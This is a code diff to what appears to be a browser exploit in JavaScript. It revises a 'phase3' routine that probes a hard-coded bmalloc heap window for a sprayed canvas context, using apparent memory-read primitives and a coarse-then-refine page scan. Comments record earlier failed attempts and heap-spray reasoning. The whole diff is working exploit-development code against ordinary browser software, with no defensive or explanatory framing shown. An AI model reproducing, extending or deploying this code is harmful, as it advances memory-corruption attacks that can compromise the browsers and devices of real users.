@@ -540,25 +540,69 @@ function phase3(){
      && chk(WHI)===true && chk(WHI+1)===false. */
   var self=window.__F1.self;
   var lo32=WLO,hi32=WHI;
-  var band0=(self-0x400000n)&~0xFFFFn;
+  /* C3 lesson (O92XOU): 768B canvas contexts live in a DIFFERENT size-class
+     region from the 192B FontFace lanes — the +-4MB band around SELF missed
+     (8192 aims + VIA-B L1 band, hit=false). New scan: the whole known
+     bmalloc window 0x1000890000..0x1001090000 (9MB, same window the F1
+     SELF scan uses), STEP 8 (doubles are 8-aligned; 0x80 skipped the
+     transform fields). Budget: 9MB/8 = 1.1M aims is too many — so scan
+     64K-aligned pages in COARSE mode first: probe ONE candidate per page
+     (offset 0) — the alias context is 768B-aligned within its page, and
+     we then refine ONLY the hit page at step 8. */
+  var WIN0=0x1000890000n,WINN=144;
   var found=0n,n=0;
-  bs('F3-SCAN-band='+hex(band0)+',n='+SCANN);
-  for(var pg=0;pg<SCANN&&!found;pg++){
-    var base=band0+BigInt(pg)*0x10000n;
-    for(var off=0;off<0x10000&&!found;off+=STEP){
-      var cand=base+BigInt(off);
-      window.__setR(cand);
-      n++;
-      if(window.__chk(lo32)===true&&window.__chk(lo32-1)===false&&
-         window.__chk(hi32)===true&&window.__chk(hi32+1)===false){
-        /* confirm: to word */
-        var tv=window.__toOf(cand);
-        if(tv===hi32){found=cand;break;}
+  var MODE=qint('f3m',2);
+  bs('F3-SCAN2-win='+hex(WIN0)+',pages='+WINN+',mode='+MODE);
+  for(var pg=0;pg<WINN&&!found;pg++){
+    var base=WIN0+BigInt(pg)*0x10000n;
+    if(MODE===2){
+      /* coarse: one aim per 64K page at offsets 0,0x300,0x600,0x900 (the
+         768B contexts tile 64K pages: 85 per page; sampling 4 offsets per
+         page catches a sentinel-bearing context when >=1 of each 4-slot
+         group carries it — spray wrote the SAME transform to ALL 80, so
+         EVERY reclaimed context carries the pair; the odds a sampled
+         offset lands inside ANY context field are high) */
+      var OFFS=[0,0x300,0x600,0x900];
+      for(var oi=0;oi<OFFS.length&&!found;oi++){
+        var cand=base+BigInt(OFFS[oi]);
+        window.__setR(cand);n++;
+        if(window.__chk(lo32)===true&&window.__chk(lo32-1)===false&&
+           window.__chk(hi32)===true&&window.__chk(hi32+1)===false){
+          var tv0=window.__toOf(cand);
+          if(tv0===hi32){found=cand;break;}
+        }
+      }
+    }else{
+      for(var off=0;off<0x10000&&!found;off+=STEP){
+        var cand=base+BigInt(off);
+        window.__setR(cand);
+        n++;
+        if(window.__chk(lo32)===true&&window.__chk(lo32-1)===false&&
+           window.__chk(hi32)===true&&window.__chk(hi32+1)===false){
+          var tv=window.__toOf(cand);
+          if(tv===hi32){found=cand;break;}
+        }
       }
     }
-    if((pg&3)===3){try{document.body.offsetHeight;}catch(e){}bs('F3-PG'+pg+'-n'+n);}
+    if((pg&7)===7){try{document.body.offsetHeight;}catch(e){}bs('F3-PG'+pg+'-n'+n);}
   }
-  bs('F3-SCAN-END-n='+n+',hit='+(found!==0n));
+  if(found&&!window.__p575brefined){
+    /* refine: walk back to the page start and re-scan the hit page at
+       step 8 to confirm the exact field address */
+    var pageH=found&~0xFFFFn;
+    var refFound=found;
+    for(var offr=0;offr<0x10000;offr+=8){
+      var candR=pageH+BigInt(offr);
+      window.__setR(candR);
+      if(window.__chk(lo32)===true&&window.__chk(lo32-1)===false&&
+         window.__chk(hi32)===true&&window.__chk(hi32+1)===false){
+        var tvR=window.__toOf(candR);
+        if(tvR===hi32){refFound=candR;break;}
+      }
+    }
+    found=refFound;
+    bs('F3-REFINED-'+hex(found));
+  }
   if(!found){
     /* VIA B: scan around L1 (cross-bench geometry) */
     var L1b=(window.__F1.bufs.length?le(window.__F1.bufs[0][0],0x58):0n);
@@ -576,7 +620,7 @@ function phase3(){
         }
       }
     }
-    bs('F3-VIAB-END-hit='+(found!==0n));
+    bs('F3-SCAN-END-n='+n+',hit='+(found!==0n)+',mode='+MODE);
   }
   if(!found){verd('bad','F3 PTR NOT FOUND');return;}
   sentAddr=found;
